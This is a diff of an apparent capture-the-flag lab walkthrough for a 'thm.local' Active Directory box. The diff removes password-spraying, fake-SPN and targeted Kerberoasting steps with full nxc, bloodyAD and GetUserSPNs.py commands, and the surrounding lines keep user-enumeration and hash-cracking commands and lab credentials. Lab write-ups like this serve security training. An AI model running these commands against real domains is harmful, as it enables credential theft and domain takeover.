@@ -111,29 +111,6 @@ john --show kerberoastables.txt
 nxc ldap ad.thm.local -u 'cody_roy' -p 'MKO)mko0' --users | grep "LDAP" | awk '{print \$5}' | grep -v "Share" | grep -v "Permissions" | grep -v -- "---" > users.txt
 ```
 
-* Perform **Password Spraying** across the enumerated user list to discover that `ZACHARY_HUNT` shares the same password.
-
-```bash
-nxc smb <TARGET_IP> -u users.txt -p 'MKO)mko0' --continue-on-success
-```
-
----
-
-### 3. Privilege Escalation (BloodHound & Targeted Kerberoasting)
-Analyze the Active Directory attack paths using `BloodHound`, which reveals that `ZACHARY_HUNT` holds **GenericWrite** permissions over `JERRI_LANCASTER`.
-
-1. Use `bloodyAD` to set a fake SPN on the `JERRI_LANCASTER` account:
-```bash
-bloodyAD --host <TARGET_IP> -d thm.local -u ZACHARY_HUNT -p 'MKO)mko0' set object JERRI_LANCASTER servicePrincipalName -v 'http/fake'
-```
-
-2. Execute **Targeted Kerberoasting** to dump and crack the account's hash:
-```bash
-GetUserSPNs.py thm.local/ZACHARY_HUNT:'MKO)mko0' -dc-ip <TARGET_IP> -request
-```
-* After cracking the hash, recover the password for `JERRI_LANCASTER`: `lovinlife!`
-
----
 
 ### 4. Lateral Movement & Domain Admin Access (RDP to Domain Admin)
 Log into the target machine via RDP using `xFreeRDP` with `JERRI_LANCASTER`'s credentials:
